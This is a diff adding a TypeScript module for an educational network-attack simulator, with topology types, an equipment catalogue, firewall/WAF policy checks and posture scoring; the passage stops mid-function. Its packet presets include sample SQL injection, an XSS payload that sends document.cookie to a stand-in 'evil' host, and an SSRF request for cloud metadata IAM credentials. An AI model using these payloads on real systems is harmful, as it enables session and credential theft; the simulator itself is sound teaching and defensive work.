@@ -1,0 +1,1373 @@
+export type HardwareType =
+  | 'attacker'
+  | 'router'
+  | 'firewall'
+  | 'waf'
+  | 'switch'
+  | 'web-server'
+  | 'database'
+  | 'siem'
+  | 'load-balancer'
+  | 'iam-idp'
+  | 'honeypot'
+  | 'vpn-gateway';
+
+export type EquipmentCategory =
+  | 'Perimeter & Routing'
+  | 'Security Appliances'
+  | 'Compute & Storage'
+  | 'Threat & Telemetry';
+
+export type LinkMedium = 'fiber' | 'ethernet' | 'encrypted-vpn';
+
+export type PacketProtocol =
+  | 'HTTPS'
+  | 'SQLI'
+  | 'XSS'
+  | 'SSRF'
+  | 'C2_BEACON'
+  | 'SYN_FLOOD'
+  | 'DNS_TUNNEL'
+  | 'ARP_SPOOF';
+
+export type PacketVerdict = 'in-flight' | 'delivered' | 'blocked' | 'alerted';
+
+export type TopologyPresetId = 'enterprise-dmz' | 'zero-trust-cloud' | 'corporate-lan';
+
+export type SecurityZone = 'External WAN' | 'DMZ' | 'Internal LAN' | 'Restricted Vault';
+
+export type AclProtocol = PacketProtocol | 'ANY' | 'TCP' | 'UDP' | 'HTTP';
+
+export interface AclRule {
+  id: string;
+  action: 'ALLOW' | 'DENY' | 'ALERT';
+  srcIp: string;
+  dstPort: string;
+  protocol: AclProtocol;
+  description: string;
+}
+
+export interface NodePolicies {
+  blockOwaspSqliXss: boolean;
+  dropExternal5432: boolean;
+  blockCloudMetadata: boolean;
+  enableDpi: boolean;
+  quarantineHost: boolean;
+  customAclRules: AclRule[];
+}
+
+export interface NetworkNode {
+  id: string;
+  type: HardwareType;
+  hostname: string;
+  ip: string;
+  cidr: string;
+  vlan?: string;
+  securityZone?: SecurityZone;
+  osFirmware?: string;
+  x: number;
+  y: number;
+  interfaces: string[];
+  listeningPorts: number[];
+  health: number;
+  compromised: boolean;
+  policies: NodePolicies;
+}
+
+export interface NetworkLink {
+  id: string;
+  srcNodeId: string;
+  srcPort: string;
+  dstNodeId: string;
+  dstPort: string;
+  medium: LinkMedium;
+  bandwidth: '1Gbps' | '10Gbps';
+  latencyMs: number;
+}
+
+export interface NetworkPacket {
+  id: string;
+  seq: number;
+  timestamp: string;
+  srcNodeId: string;
+  dstNodeId: string;
+  pathNodeIds: string[];
+  currentHopIndex: number;
+  srcIp: string;
+  dstIp: string;
+  srcPort: number;
+  dstPort: number;
+  protocol: PacketProtocol;
+  httpMethod: string;
+  payload: string;
+  mitreId: string | null;
+  progress: number; // 0..100 across full path
+  verdict: PacketVerdict;
+  blockedByNodeId?: string;
+  blockReason?: string;
+  hexDump: string;
+}
+
+export interface InterfaceCounter {
+  rx: number;
+  tx: number;
+  dropped: number;
+}
+
+export interface LinkCounter {
+  frames: number;
+  dropped: number;
+  mbps: number;
+}
+
+export interface SiemAlertRecord {
+  id: string;
+  timestamp: string;
+  sourceNodeId: string;
+  sourceHostname: string;
+  severity: 'CRITICAL' | 'HIGH' | 'MEDIUM';
+  code: string;
+  message: string;
+  pathNodeIds?: string[];
+}
+
+export interface NatSessionEntry {
+  id: string;
+  srcIpPort: string;
+  natIp: string;
+  dstIpPort: string;
+  protocol: PacketProtocol;
+  state: 'ESTABLISHED' | 'DROPPED';
+  timestamp: string;
+}
+
+export interface PostureAuditResult {
+  score: number;
+  grade: 'A' | 'B' | 'C' | 'D';
+  findings: string[];
+}
+
+export interface NetworkSimulationState {
+  presetId: TopologyPresetId;
+  nodes: NetworkNode[];
+  links: NetworkLink[];
+  packets: NetworkPacket[];
+  packetHistory: NetworkPacket[];
+  nextSeq: number;
+  stats: {
+    totalSent: number;
+    delivered: number;
+    blocked: number;
+    alerted: number;
+  };
+  interfaceStats?: Record<string, InterfaceCounter>;
+  linkStats?: Record<string, LinkCounter>;
+  siemAlerts?: SiemAlertRecord[];
+  natSessions?: NatSessionEntry[];
+}
+
+export interface EquipmentCatalogItem {
+  type: HardwareType;
+  name: string;
+  model: string;
+  category: EquipmentCategory;
+  osiLayer: string;
+  recommendedZone: SecurityZone;
+  commonVectors: string[];
+  defaultHostname: string;
+  defaultIp: string;
+  defaultCidr: string;
+  interfaces: string[];
+  listeningPorts: number[];
+  description: string;
+}
+
+export const EQUIPMENT_CATALOG: EquipmentCatalogItem[] = [
+  {
+    type: 'router',
+    name: 'Core Edge Router',
+    model: 'Cisco ISR 4451',
+    category: 'Perimeter & Routing',
+    osiLayer: 'L3 (Network)',
+    recommendedZone: 'External WAN',
+    commonVectors: ['BGP Route Hijack', 'ICMP Redirects', 'SYN Flood'],
+    defaultHostname: 'edge-rtr-01',
+    defaultIp: '10.0.0.1',
+    defaultCidr: '10.0.0.0/24',
+    interfaces: ['wan0', 'lan0', 'dmz0'],
+    listeningPorts: [22, 179],
+    description: 'BGP/OSPF edge router with WAN, LAN, and DMZ interfaces.',
+  },
+  {
+    type: 'switch',
+    name: 'Managed Core Switch',
+    model: 'Catalyst 9300-24P',
+    category: 'Perimeter & Routing',
+    osiLayer: 'L2 / L3 (Data Link)',
+    recommendedZone: 'Internal LAN',
+    commonVectors: ['ARP Cache Poisoning', 'MAC Flooding', 'VLAN Hopping'],
+    defaultHostname: 'core-sw-01',
+    defaultIp: '10.0.10.2',
+    defaultCidr: '10.0.10.0/24',
+    interfaces: ['gi0/1', 'gi0/2', 'gi0/3', 'gi0/4'],
+    listeningPorts: [22, 161],
+    description: '24-port L2/L3 managed switch supporting 802.1Q VLAN segmentation.',
+  },
+  {
+    type: 'load-balancer',
+    name: 'L7 Load Balancer',
+    model: 'F5 BIG-IP / Envoy L7',
+    category: 'Perimeter & Routing',
+    osiLayer: 'L4 / L7 (Application)',
+    recommendedZone: 'DMZ',
+    commonVectors: ['HTTP Request Smuggling', 'SYN Flood Burst', 'TLS Downgrade'],
+    defaultHostname: 'lb-vip-01',
+    defaultIp: '10.0.4.10',
+    defaultCidr: '10.0.4.0/24',
+    interfaces: ['vip0', 'pool0', 'pool1'],
+    listeningPorts: [80, 443],
+    description: 'Distributes HTTP/HTTPS flows across backend web servers and enforces burst rate-limiting.',
+  },
+  {
+    type: 'firewall',
+    name: 'Next-Gen Firewall',
+    model: 'PA-3220 NGFW',
+    category: 'Security Appliances',
+    osiLayer: 'L3–L7 (Stateful + DPI)',
+    recommendedZone: 'DMZ',
+    commonVectors: ['Port Scanning', 'Egress C2 Beaconing', 'DNS Tunneling'],
+    defaultHostname: 'ngfw-01',
+    defaultIp: '10.0.1.1',
+    defaultCidr: '10.0.1.0/24',
+    interfaces: ['untrust0', 'trust0', 'mgmt0'],
+    listeningPorts: [443, 22],
+    description: 'Stateful NGFW with DPI, zone ACLs, and C2/SQLi inspection.',
+  },
+  {
+    type: 'waf',
+    name: 'Layer-7 Edge WAF',
+    model: 'F5 ASM / ModSec',
+    category: 'Security Appliances',
+    osiLayer: 'L7 (Application)',
+    recommendedZone: 'DMZ',
+    commonVectors: ['SQL Injection', 'Stored/Reflected XSS', 'SSRF Filter Bypass'],
+    defaultHostname: 'waf-proxy-01',
+    defaultIp: '10.0.5.10',
+    defaultCidr: '10.0.5.0/24',
+    interfaces: ['in0', 'out0'],
+    listeningPorts: [80, 443],
+    description: 'Reverse-proxy WAF enforcing OWASP Core Rule Set signatures.',
+  },
+  {
+    type: 'vpn-gateway',
+    name: 'VPN Concentrator',
+    model: 'WireGuard / IPsec GW',
+    category: 'Security Appliances',
+    osiLayer: 'L3 / L4 (Encrypted Tunnel)',
+    recommendedZone: 'DMZ',
+    commonVectors: ['Credential Stuffing', 'IKEv1 Brute-Force', 'Split-Tunnel Pivot'],
+    defaultHostname: 'vpn-gw-01',
+    defaultIp: '10.0.2.1',
+    defaultCidr: '10.0.2.0/24',
+    interfaces: ['wan0', 'tunnel0'],
+    listeningPorts: [500, 4500, 51820],
+    description: 'Wraps remote traffic in encrypted tunnels and blocks unauthenticated WAN access.',
+  },
+  {
+    type: 'web-server',
+    name: 'Production App Server',
+    model: 'NGINX + Node 24 Blade',
+    category: 'Compute & Storage',
+    osiLayer: 'L7 (Application)',
+    recommendedZone: 'DMZ',
+    commonVectors: ['SQLi', 'XSS', 'OS Command Injection', 'SSRF'],
+    defaultHostname: 'app-prod-01',
+    defaultIp: '10.0.10.20',
+    defaultCidr: '10.0.10.0/24',
+    interfaces: ['eth0'],
+    listeningPorts: [80, 443, 8080],
+    description: 'Application tier serving REST APIs and frontend assets.',
+  },
+  {
+    type: 'database',
+    name: 'Core SQL / Vault Cluster',
+    model: 'PostgreSQL 16 HA',
+    category: 'Compute & Storage',
+    osiLayer: 'L7 (Data Store)',
+    recommendedZone: 'Restricted Vault',
+    commonVectors: ['Direct :5432 Exposure', 'SQLi Exfiltration', 'Default Creds'],
+    defaultHostname: 'db-vault-01',
+    defaultIp: '10.0.20.50',
+    defaultCidr: '10.0.20.0/24',
+    interfaces: ['eth0'],
+    listeningPorts: [5432],
+    description: 'High-security relational database & secrets tier on port 5432.',
+  },
+  {
+    type: 'iam-idp',
+    name: 'Identity Provider / AD',
+    model: 'Okta / AD DS 2025',
+    category: 'Compute & Storage',
+    osiLayer: 'L7 (Identity & Auth)',
+    recommendedZone: 'Internal LAN',
+    commonVectors: ['Kerberoasting', 'JWT Alg-None Forgery', 'Pass-the-Hash'],
+    defaultHostname: 'iam-idp-01',
+    defaultIp: '10.0.30.10',
+    defaultCidr: '10.0.30.0/24',
+    interfaces: ['eth0', 'mgmt0'],
+    listeningPorts: [389, 636, 443],
+    description: 'Validates auth tokens and acts as high-value identity/privilege-escalation target.',
+  },
+  {
+    type: 'attacker',
+    name: 'Kali Threat Node',
+    model: 'External WAN Adversary',
+    category: 'Threat & Telemetry',
+    osiLayer: 'L2–L7 (Offensive)',
+    recommendedZone: 'External WAN',
+    commonVectors: ['Reconnaissance', 'Exploit Delivery', 'C2 Beaconing'],
+    defaultHostname: 'kali-red-01',
+    defaultIp: '203.0.113.50',
+    defaultCidr: '203.0.113.0/24',
+    interfaces: ['eth0'],
+    listeningPorts: [4444],
+    description: 'External threat actor workstation launching L3–L7 probes.',
+  },
+  {
+    type: 'honeypot',
+    name: 'Deception Honeypot',
+    model: 'Cowrie / Thinkst Canary',
+    category: 'Threat & Telemetry',
+    osiLayer: 'L4–L7 (Deception)',
+    recommendedZone: 'Internal LAN',
+    commonVectors: ['Lateral Movement', 'SMB/SSH Scanning', 'Credential Traps'],
+    defaultHostname: 'canary-trap-01',
+    defaultIp: '10.0.10.250',
+    defaultCidr: '10.0.10.0/24',
+    interfaces: ['decoy0'],
+    listeningPorts: [22, 445, 3389],
+    description: 'Attracts lateral-movement probes and immediately emits DECEPTION_TRIGGERED to SIEM.',
+  },
+  {
+    type: 'siem',
+    name: 'SIEM & SOC Collector',
+    model: 'Elastic / Splunk Node',
+    category: 'Threat & Telemetry',
+    osiLayer: 'L7 (Telemetry)',
+    recommendedZone: 'Internal LAN',
+    commonVectors: ['Log Tampering', 'Alert Fatigue / Flooding'],
+    defaultHostname: 'siem-soc-01',
+    defaultIp: '10.0.99.10',
+    defaultCidr: '10.0.99.0/24',
+    interfaces: ['eth0'],
+    listeningPorts: [514, 9200],
+    description: 'Telemetry collector receiving mirrored firewall/WAF/honeypot alert spans.',
+  },
+];
+
+export function createDefaultPolicies(type: HardwareType): NodePolicies {
+  return {
+    blockOwaspSqliXss: type === 'waf',
+    dropExternal5432: type === 'firewall',
+    blockCloudMetadata: type === 'waf' || type === 'firewall',
+    enableDpi: false,
+    quarantineHost: false,
+    customAclRules: [],
+  };
+}
+
+export function isValidIpv4(ip: string): boolean {
+  const parts = ip.trim().split('.');
+  if (parts.length !== 4) return false;
+  return parts.every((p) => /^\d{1,3}$/.test(p) && Number(p) >= 0 && Number(p) <= 255);
+}
+
+export function isValidCidr(cidr: string): boolean {
+  const [ip, mask] = cidr.trim().split('/');
+  if (!ip || mask === undefined) return false;
+  if (!isValidIpv4(ip)) return false;
+  return /^\d{1,2}$/.test(mask) && Number(mask) >= 0 && Number(mask) <= 32;
+}
+
+function ipToInt(ip: string): number {
+  return ip
+    .split('.')
+    .reduce((acc, oct) => ((acc << 8) | (Number(oct) & 255)) >>> 0, 0);
+}
+
+export function matchesIpOrCidr(ip: string, rulePattern: string): boolean {
+  const pat = rulePattern.trim();
+  if (!pat || pat === '*' || pat.toUpperCase() === 'ANY' || pat === '0.0.0.0/0') return true;
+  if (!pat.includes('/')) return ip.trim() === pat;
+  if (!isValidIpv4(ip) || !isValidCidr(pat)) return false;
+  const [netIp, prefixStr] = pat.split('/');
+  const prefix = Number(prefixStr);
+  const mask = prefix === 0 ? 0 : (~0 << (32 - prefix)) >>> 0;
+  return (ipToInt(ip) & mask) === (ipToInt(netIp) & mask);
+}
+
+const DEFAULT_OS_BY_TYPE: Record<HardwareType, string> = {
+  attacker: 'Kali Linux 2025.2',
+  router: 'Cisco IOS-XE 17.9',
+  firewall: 'PAN-OS 11.1',
+  waf: 'F5 TMOS 17.1 / ModSec',
+  switch: 'Catalyst IOS-XE 17.6',
+  'web-server': 'Ubuntu 24.04 LTS',
+  database: 'PostgreSQL 16 HA / RHEL 9',
+  siem: 'Elastic Stack 8.15',
+  'load-balancer': 'F5 BIG-IP / Envoy 1.31',
+  'iam-idp': 'Okta / AD DS 2025',
+  honeypot: 'Cowrie / Thinkst Canary',
+  'vpn-gateway': 'WireGuard / StrongSwan IPsec',
+};
+
+const DEFAULT_ZONE_BY_TYPE: Record<HardwareType, SecurityZone> = {
+  attacker: 'External WAN',
+  router: 'External WAN',
+  firewall: 'DMZ',
+  waf: 'DMZ',
+  switch: 'Internal LAN',
+  'web-server': 'DMZ',
+  database: 'Restricted Vault',
+  siem: 'Internal LAN',
+  'load-balancer': 'DMZ',
+  'iam-idp': 'Internal LAN',
+  honeypot: 'Internal LAN',
+  'vpn-gateway': 'DMZ',
+};
+
+export function createHardwareNode(
+  type: HardwareType,
+  x: number,
+  y: number,
+  overrides: Partial<NetworkNode> = {}
+): NetworkNode {
+  const tpl = EQUIPMENT_CATALOG.find((e) => e.type === type) || EQUIPMENT_CATALOG[0];
+  const suffix = Math.floor(10 + Math.random() * 89);
+  return {
+    id: overrides.id || `${type}-${Date.now().toString(36)}-${suffix}`,
+    type,
+    hostname: overrides.hostname || tpl.defaultHostname,
+    ip: overrides.ip || tpl.defaultIp,
+    cidr: overrides.cidr || tpl.defaultCidr,
+    vlan: overrides.vlan || (type === 'switch' ? 'VLAN 10' : undefined),
+    securityZone: overrides.securityZone || DEFAULT_ZONE_BY_TYPE[type],
+    osFirmware: overrides.osFirmware || DEFAULT_OS_BY_TYPE[type],
+    x,
+    y,
+    interfaces: overrides.interfaces || [...tpl.interfaces],
+    listeningPorts: overrides.listeningPorts || [...tpl.listeningPorts],
+    health: overrides.health ?? 100,
+    compromised: overrides.compromised ?? false,
+    policies: overrides.policies || createDefaultPolicies(type),
+  };
+}
+
+export function removeNodeCascade(
+  state: NetworkSimulationState,
+  nodeId: string
+): NetworkSimulationState {
+  return {
+    ...state,
+    nodes: state.nodes.filter((n) => n.id !== nodeId),
+    links: state.links.filter((l) => l.srcNodeId !== nodeId && l.dstNodeId !== nodeId),
+    packets: state.packets.filter(
+      (p) =>
+        p.srcNodeId !== nodeId &&
+        p.dstNodeId !== nodeId &&
+        !p.pathNodeIds.includes(nodeId)
+    ),
+  };
+}
+
+export function removeLink(
+  state: NetworkSimulationState,
+  linkId: string
+): NetworkSimulationState {
+  return {
+    ...state,
+    links: state.links.filter((l) => l.id !== linkId),
+  };
+}
+
+export function duplicateNode(
+  state: NetworkSimulationState,
+  nodeId: string
+): { nextState: NetworkSimulationState; newNode: NetworkNode | null } {
+  const orig = state.nodes.find((n) => n.id === nodeId);
+  if (!orig) return { nextState: state, newNode: null };
+  const cloned = createHardwareNode(orig.type, orig.x + 40, orig.y + 40, {
+    hostname: `${orig.hostname}-copy`,
+    ip: orig.ip,
+    cidr: orig.cidr,
+    vlan: orig.vlan,
+    securityZone: orig.securityZone,
+    osFirmware: orig.osFirmware,
+    interfaces: [...orig.interfaces],
+    listeningPorts: [...orig.listeningPorts],
+    policies: {
+      ...orig.policies,
+      customAclRules: orig.policies.customAclRules.map((r) => ({ ...r })),
+    },
+  });
+  return {
+    nextState: { ...state, nodes: [...state.nodes, cloned] },
+    newNode: cloned,
+  };
+}
+
+export function updateNodeProperties(
+  state: NetworkSimulationState,
+  nodeId: string,
+  patch: Partial<NetworkNode>
+): NetworkSimulationState {
+  return {
+    ...state,
+    nodes: state.nodes.map((n) => (n.id === nodeId ? { ...n, ...patch } : n)),
+  };
+}
+
+function toHexDump(text: string): string {
+  const slice = text.slice(0, 64);
+  const lines: string[] = [];
+  for (let i = 0; i < slice.length; i += 16) {
+    const chunk = slice.slice(i, i + 16);
+    const hex = Array.from(chunk)
+      .map((c) => c.charCodeAt(0).toString(16).padStart(2, '0'))
+      .join(' ');
+    const ascii = chunk.replace(/[^\x20-\x7e]/g, '.');
+    lines.push(`${i.toString(16).padStart(4, '0')}  ${hex.padEnd(47, ' ')}  |${ascii}|`);
+  }
+  return lines.join('\n');
+}
+
+export function findShortestPath(
+  nodes: NetworkNode[],
+  links: NetworkLink[],
+  srcNodeId: string,
+  dstNodeId: string
+): string[] {
+  if (srcNodeId === dstNodeId) return [srcNodeId];
+  const nodeSet = new Set(nodes.map((n) => n.id));
+  if (!nodeSet.has(srcNodeId) || !nodeSet.has(dstNodeId)) return [];
+
+  const adj = new Map<string, string[]>();
+  for (const id of nodeSet) adj.set(id, []);
+  for (const l of links) {
+    if (nodeSet.has(l.srcNodeId) && nodeSet.has(l.dstNodeId)) {
+      adj.get(l.srcNodeId)!.push(l.dstNodeId);
+      adj.get(l.dstNodeId)!.push(l.srcNodeId);
+    }
+  }
+
+  const queue: string[][] = [[srcNodeId]];
+  const visited = new Set<string>([srcNodeId]);
+  while (queue.length > 0) {
+    const path = queue.shift()!;
+    const tail = path[path.length - 1];
+    if (tail === dstNodeId) return path;
+    for (const next of adj.get(tail) || []) {
+      if (!visited.has(next)) {
+        visited.add(next);
+        queue.push([...path, next]);
+      }
+    }
+  }
+  return [];
+}
+
+function matchesAclProtocol(packetProto: PacketProtocol, ruleProto: AclProtocol): boolean {
+  if (ruleProto === 'ANY') return true;
+  if (ruleProto === 'HTTP') {
+    return packetProto === 'HTTPS' || packetProto === 'SQLI' || packetProto === 'XSS' || packetProto === 'SSRF';
+  }
+  if (ruleProto === 'TCP') {
+    return packetProto !== 'DNS_TUNNEL' && packetProto !== 'ARP_SPOOF';
+  }
+  if (ruleProto === 'UDP') {
+    return packetProto === 'DNS_TUNNEL';
+  }
+  return ruleProto === packetProto;
+}
+
+export function evaluateNodePolicy(
+  node: NetworkNode,
+  packet: NetworkPacket
+): { blocked: boolean; alerted?: boolean; reason?: string } {
+  const p = node.policies;
+  if (p.quarantineHost) {
+    return { blocked: true, reason: `${node.hostname} is quarantined (all traffic dropped)` };
+  }
+
+  for (const rule of p.customAclRules) {
+    const ipMatch = matchesIpOrCidr(packet.srcIp, rule.srcIp);
+    const portMatch =
+      rule.dstPort === '*' || rule.dstPort.toUpperCase() === 'ANY' || Number(rule.dstPort) === packet.dstPort;
+    const protoMatch = matchesAclProtocol(packet.protocol, rule.protocol);
+    if (ipMatch && portMatch && protoMatch) {
+      if (rule.action === 'DENY') {
+        return { blocked: true, reason: `ACL DENY (${rule.srcIp} -> :${rule.dstPort}) on ${node.hostname}` };
+      }
+      if (rule.action === 'ALLOW') {
+        return { blocked: false };
+      }
+      if (rule.action === 'ALERT') {
+        return { blocked: false, alerted: true, reason: `ACL ALERT (${rule.srcIp} -> :${rule.dstPort}) on ${node.hostname}` };
+      }
+    }
+  }
+
+  if (p.blockOwaspSqliXss && (packet.protocol === 'SQLI' || packet.protocol === 'XSS')) {
+    return {
+      blocked: true,
+      reason: `OWASP CRS blocked ${packet.protocol} signature at ${node.hostname}`,
+    };
+  }
+
+  if (p.dropExternal5432 && packet.dstPort === 5432 && packet.srcIp.startsWith('203.')) {
+    return {
+      blocked: true,
+      reason: `NGFW dropped external WAN access to :5432 on ${node.hostname}`,
+    };
+  }
+
+  if (
+    p.blockCloudMetadata &&
+    (packet.protocol === 'SSRF' || packet.payload.includes('169.254.169.254'))
+  ) {
+    return {
+      blocked: true,
+      reason: `Egress/WAF policy blocked IMDSv1 SSRF (169.254.169.254) at ${node.hostname}`,
+    };
+  }
+
+  if (
+    p.enableDpi &&
+    (packet.protocol === 'C2_BEACON' ||
+      packet.protocol === 'DNS_TUNNEL' ||
+      packet.protocol === 'ARP_SPOOF' ||
+      packet.protocol === 'SYN_FLOOD')
+  ) {
+    return {
+      blocked: true,
+      reason: `DPI Engine dropped ${packet.protocol} anomaly at ${node.hostname}`,
+    };
+  }
+
+  return { blocked: false };
+}
+
+export const PROTOCOL_PRESETS: Record<
+  PacketProtocol,
+  { dstPort: number; httpMethod: string; payload: string; mitreId: string | null }
+> = {
+  HTTPS: {
+    dstPort: 443,
+    httpMethod: 'GET',
+    payload: 'GET /api/v1/health HTTP/1.1\nHost: app.cybersim.local\nAccept: application/json',
+    mitreId: null,
+  },
+  SQLI: {
+    dstPort: 443,
+    httpMethod: 'POST',
+    payload: "POST /api/v1/auth/login HTTP/1.1\n{\"username\":\"admin' OR '1'='1' --\",\"password\":\"x\"}",
+    mitreId: 'T1190',
+  },
+  XSS: {
+    dstPort: 443,
+    httpMethod: 'POST',
+    payload: 'POST /api/v1/tickets HTTP/1.1\n{"comment":"<img src=x onerror=fetch(\'//evil/?c=\'+document.cookie)>"}',
+    mitreId: 'T1059.007',
+  },
+  SSRF: {
+    dstPort: 8080,
+    httpMethod: 'GET',
+    payload: 'GET /api/v1/preview?url=http://169.254.169.254/latest/meta-data/iam/ HTTP/1.1',
+    mitreId: 'T1552.005',
+  },
+  C2_BEACON: {
+    dstPort: 443,
+    httpMethod: 'POST',
+    payload: 'TLSv1.3 C2 Beacon -> host=WS04&cmd=exfil_sam&ja3=72a589da586844d7',
+    mitreId: 'T1071',
+  },
+  SYN_FLOOD: {
+    dstPort: 80,
+    httpMethod: 'TCP_SYN',
+    payload: 'TCP [SYN] Seq=0 Win=64240 Len=0 (Spoofed Flood Burst x1000)',
+    mitreId: 'T1498',
+  },
+  DNS_TUNNEL: {
+    dstPort: 53,
+    httpMethod: 'DNS_TXT',
+    payload: 'DNS Standard Query TXT 435942455253494d.exfil.c2.local',
+    mitreId: 'T1071.004',
+  },
+  ARP_SPOOF: {
+    dstPort: 0,
+    httpMethod: 'ARP_REPLY',
+    payload: 'ARP Reply: 10.0.10.1 is-at 00:0c:29:aa:bb:cc (Gratuitous Spoof)',
+    mitreId: 'T1557.002',
+  },
+};
+
+export function spawnPacket(
+  state: NetworkSimulationState,
+  opts: {
+    srcNodeId: string;
+    dstNodeId: string;
+    protocol: PacketProtocol;
+    dstPort?: number;
+    payload?: string;
+  }
+): NetworkSimulationState {
+  const src = state.nodes.find((n) => n.id === opts.srcNodeId);
+  const dst = state.nodes.find((n) => n.id === opts.dstNodeId);
+  if (!src || !dst) return state;
+
+  const pathNodeIds = findShortestPath(state.nodes, state.links, src.id, dst.id);
+  if (pathNodeIds.length < 2) return state;
+
+  const preset = PROTOCOL_PRESETS[opts.protocol];
+  const payload = opts.payload ?? preset.payload;
+  const dstPort = opts.dstPort ?? preset.dstPort;
+  const seq = state.nextSeq;
+
+  const packet: NetworkPacket = {
+    id: `pkt-${seq}-${Date.now().toString(36)}`,
+    seq,
+    timestamp: new Date().toISOString().slice(11, 23),
+    srcNodeId: src.id,
+    dstNodeId: dst.id,
+    pathNodeIds,
+    currentHopIndex: 0,
+    srcIp: src.ip,
+    dstIp: dst.ip,
+    srcPort: 40000 + (seq % 20000),
+    dstPort,
+    protocol: opts.protocol,
+    httpMethod: preset.httpMethod,
+    payload,
+    mitreId: preset.mitreId,
+    progress: 0,
+    verdict: 'in-flight',
+    hexDump: toHexDump(payload),
+  };
+
+  return {
+    ...state,
+    packets: [...state.packets, packet],
+    packetHistory: [packet, ...state.packetHistory].slice(0, 120),
+    nextSeq: seq + 1,
+    stats: {
+      ...state.stats,
+      totalSent: state.stats.totalSent + 1,
+    },
+  };
+}
+
+export function computePostureScore(state: NetworkSimulationState): PostureAuditResult {
+  let score = 50;
+  const findings: string[] = [];
+
+  const hasFw = state.nodes.some((n) => n.type === 'firewall');
+  const hasWaf = state.nodes.some((n) => n.type === 'waf' && n.policies.blockOwaspSqliXss);
+  const hasSiem = state.nodes.some((n) => n.type === 'siem');
+  const hasDpi = state.nodes.some((n) => n.policies.enableDpi || n.policies.dropExternal5432);
+  const hasDeceptionOrVpn = state.nodes.some(
+    (n) => n.type === 'honeypot' || n.type === 'vpn-gateway'
+  );
+
+  if (hasFw) {
+    score += 15;
+  } else {
+    findings.push('Missing NGFW perimeter segmentation');
+  }
+  if (hasWaf) {
+    score += 12;
+  } else {
+    findings.push('Enable Layer-7 WAF OWASP SQLi/XSS protection');
+  }
+  if (hasSiem) {
+    score += 10;
+  } else {
+    findings.push('No SIEM collector attached for telemetry');
+  }
+  if (hasDpi) score += 8;
+  if (hasDeceptionOrVpn) score += 5;
+
+  // Penalize direct WAN/Attacker -> Database/IdP links without intermediate inspection
+  const nodeMap = new Map(state.nodes.map((n) => [n.id, n]));
+  const directWanToVault = state.links.some((l) => {
+    const a = nodeMap.get(l.srcNodeId);
+    const b = nodeMap.get(l.dstNodeId);
+    if (!a || !b) return false;
+    const isWanA = a.type === 'attacker' || a.securityZone === 'External WAN';
+    const isVaultB = b.type === 'database' || b.type === 'iam-idp' || b.securityZone === 'Restricted Vault';
+    const isWanB = b.type === 'attacker' || b.securityZone === 'External WAN';
+    const isVaultA = a.type === 'database' || a.type === 'iam-idp' || a.securityZone === 'Restricted Vault';
+    return (isWanA && isVaultB) || (isWanB && isVaultA);
+  });
+
+  if (directWanToVault) {
+    score -= 25;
+    findings.push('CRITICAL: Direct WAN-to-Vault/DB link bypasses perimeter firewall');
+  }
+
+  const compromisedCount = state.nodes.filter((n) => n.compromised).length;
+  if (compromisedCount > 0) {
+    score -= compromisedCount * 10;
+    findings.push(`${compromisedCount} host(s) currently compromised`);
+  }
+
+  const clamped = Math.max(0, Math.min(100, score));
+  const grade = clamped >= 85 ? 'A' : clamped >= 70 ? 'B' : clamped >= 50 ? 'C' : 'D';
+  return { score: clamped, grade, findings };
+}
+
+export function getReachableBlastRadius(
+  nodes: NetworkNode[],
+  links: NetworkLink[],
+  startNodeId: string
+): { reachableNodeIds: string[]; exposedPorts: number[] } {
+  const nodeMap = new Map(nodes.map((n) => [n.id, n]));
+  if (!nodeMap.has(startNodeId)) return { reachableNodeIds: [], exposedPorts: [] };
+
+  const visited = new Set<string>([startNodeId]);
+  const queue = [startNodeId];
+  while (queue.length > 0) {
+    const cur = queue.shift()!;
+    for (const l of links) {
+      const next = l.srcNodeId === cur ? l.dstNodeId : l.dstNodeId === cur ? l.srcNodeId : null;
+      if (!next || visited.has(next)) continue;
+      const nextNode = nodeMap.get(next);
+      if (nextNode?.policies.quarantineHost) continue;
+      visited.add(next);
+      queue.push(next);
+    }
+  }
+
+  visited.delete(startNodeId);
+  const reachableNodeIds = Array.from(visited);
+  const portSet = new Set<number>();
+  for (const id of reachableNodeIds) {
+    for (const p of nodeMap.get(id)?.listeningPorts || []) {
+      portSet.add(p);
+    }
+  }
+  return {
+    reachableNodeIds,
+    exposedPorts: Array.from(portSet).sort((a, b) => a - b),
+  };
+}
+
+export function stepSimulation(
+  state: NetworkSimulationState,
+  deltaProgress = 12
+): NetworkSimulationState {
+  if (state.packets.length === 0) return state;
+
+  let deliveredDelta = 0;
+  let blockedDelta = 0;
+  let alertedDelta = 0;
+  const nextNodes = state.nodes.map((n) => ({ ...n }));
+  const nodeMap = new Map(nextNodes.map((n) => [n.id, n]));
+  const updatedPackets: NetworkPacket[] = [];
+  const historyUpdates = new Map<string, NetworkPacket>();
+  const nextIfStats: Record<string, InterfaceCounter> = { ...(state.interfaceStats || {}) };
+  const nextLinkStats: Record<string, LinkCounter> = { ...(state.linkStats || {}) };
+  const newAlerts: SiemAlertRecord[] = [];
+  const newSessions: NatSessionEntry[] = [];
+
+  const resolveNatIp = (pkt: NetworkPacket) => {
+    const natHop = pkt.pathNodeIds
+      .map((id) => nodeMap.get(id))
+      .find((n) => n && (n.type === 'firewall' || n.type === 'router'));
+    return natHop ? natHop.ip : '— (Direct)';
+  };
+
+  const bumpIf = (nodeId: string, port: string, field: keyof InterfaceCounter) => {
+    const key = `${nodeId}:${port}`;
+    const cur = nextIfStats[key] || { rx: 0, tx: 0, dropped: 0 };
+    nextIfStats[key] = { ...cur, [field]: cur[field] + 1 };
+  };
+
+  for (const pkt of state.packets) {
+    if (pkt.verdict !== 'in-flight') continue;
+
+    const prevHopIndex = pkt.currentHopIndex;
+    const nextProgress = Math.min(100, pkt.progress + deltaProgress);
+    const totalHops = Math.max(1, pkt.pathNodeIds.length - 1);
+    const hopIndex = Math.min(
+      pkt.pathNodeIds.length - 1,
+      Math.floor((nextProgress / 100) * totalHops)
+    );
+
+    // Record TX/RX interface and link counters for newly traversed hops
+    for (let h = prevHopIndex; h < hopIndex; h++) {
+      const aId = pkt.pathNodeIds[h];
+      const bId = pkt.pathNodeIds[h + 1];
+      const link = state.links.find(
+        (l) =>
+          (l.srcNodeId === aId && l.dstNodeId === bId) ||
+          (l.srcNodeId === bId && l.dstNodeId === aId)
+      );
+      if (link) {
+        const aPort = link.srcNodeId === aId ? link.srcPort : link.dstPort;
+        const bPort = link.srcNodeId === bId ? link.srcPort : link.dstPort;
+        bumpIf(aId, aPort, 'tx');
+        bumpIf(bId, bPort, 'rx');
+        const curLink = nextLinkStats[link.id] || { frames: 0, dropped: 0, mbps: 0 };
+        nextLinkStats[link.id] = {
